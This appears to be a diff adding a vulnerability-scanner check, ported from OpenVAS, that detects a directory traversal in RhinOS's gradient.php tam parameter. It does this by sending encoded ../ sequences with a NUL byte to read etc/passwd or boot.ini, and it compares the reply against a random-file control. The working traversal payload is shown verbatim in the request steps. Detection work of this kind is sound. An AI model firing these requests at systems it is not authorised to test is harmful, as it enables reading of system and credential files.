@@ -1,0 +1,103 @@
+# RhinOS <= 3.0 r1113 admin/lib/gradient/gradient.php tam directory traversal (no CVE)
+#
+# gradient.php opens the file named by the tam parameter, so a value of encoded ../ sequences (..%2f) ending in a
+# system file and a NUL byte is read and printed (directory traversal).
+#
+# Detection (QoD 75, read-only): GET <dir>/admin/lib/gradient/gradient.php?tam=(..%2f x18)etc/passwd%00 (and
+# boot.ini on Windows) must come back with a passwd line ("root:...:0:0") or the "[boot loader]" section, under
+# /rhinos, /rhinos-es-3.0 and the site root. Control: the same request for a random absent file must carry neither.
+# The raw request goes through tcp_connect so the sequences reach the server unchanged. Only a marker name is
+# recorded, never the file content.
+#
+# Ported from OpenVAS/Greenbone NASL 2011/gb_rhinos_46731.nasl (GPL-2.0-only);
+# improvements: a random-absent-file control and a verbatim request.
+uid: 91f4b6a2-5d03-4c7e-8e19-b2a7c0d38f46
+name: "RhinOS gradient.php tam directory traversal"
+description: |
+  RhinOS 3.0 r1113 and earlier open the file named by the tam parameter of admin/lib/gradient/gradient.php without
+  validation, which lets a remote attacker read any file the web server can read.
+
+  This check requests that script under /rhinos, /rhinos-es-3.0 and the site root with a tam value of encoded
+  ../ sequences ending in etc/passwd (and boot.ini) followed by a NUL byte, and reports the application when the
+  reply carries a passwd line (root:...:0:0) or the boot.ini [boot loader] section. The same request for a random
+  absent file must carry neither. Only a marker name is recorded.
+cves: []
+severity: medium
+cvss: 5.0
+category: file-read
+confidence_base: 0.30
+tags: [rhinos, php, directory-traversal, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    store_as: rnd
+    code: |
+      #{ name: "noctis" + rand_str(10) }
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+    loop:
+      over: ["/rhinos", "/rhinos-es-3.0", ""]
+      var: bd
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+
+  - id: init-bi
+    action: set_var
+    var_name: bi
+    var_value: {connected: false, banner: ""}
+
+  - id: ctl
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{bd}}/admin/lib/gradient/gradient.php?tam=..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc/{{rnd.name}}%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: pw
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{bd}}/admin/lib/gradient/gradient.php?tam=..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 15
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && !ereg("root:.*:0:0", ctl.banner) && !ereg("\\[boot loader\\]", ctl.banner)'
+    store_as: pw
+
+  - id: bi
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{bd}}/admin/lib/gradient/gradient.php?tam=..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fboot.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 15
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && !ereg("root:.*:0:0", ctl.banner) && !ereg("\\[boot loader\\]", ctl.banner)'
+    store_as: bi
+
+  - id: check
+    action: script
+    code: |
+      let a = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      let b = if type_of(bi.banner) == "string" { bi.banner } else { "" };
+      #{ ok: ereg("root:.*:0:0", a) || ereg("\\[boot loader\\]", b) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "RhinOS gradient.php tam directory traversal"
+        description: "A request for gradient.php with a tam value of encoded ../ sequences ending in a system file and a NUL byte returned the file content marker, while the same request for a random absent file did not: files outside the web root can be read."
+        remediation: "Remove or update RhinOS; the tam parameter must be validated and never used to build a file path."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{bd}}/admin/lib/gradient/gradient.php?tam=(..%2f x18)<system file>%00 returned a passwd line (root:...:0:0) or the boot.ini [boot loader] section; the random-file control did not"
+      stop: true
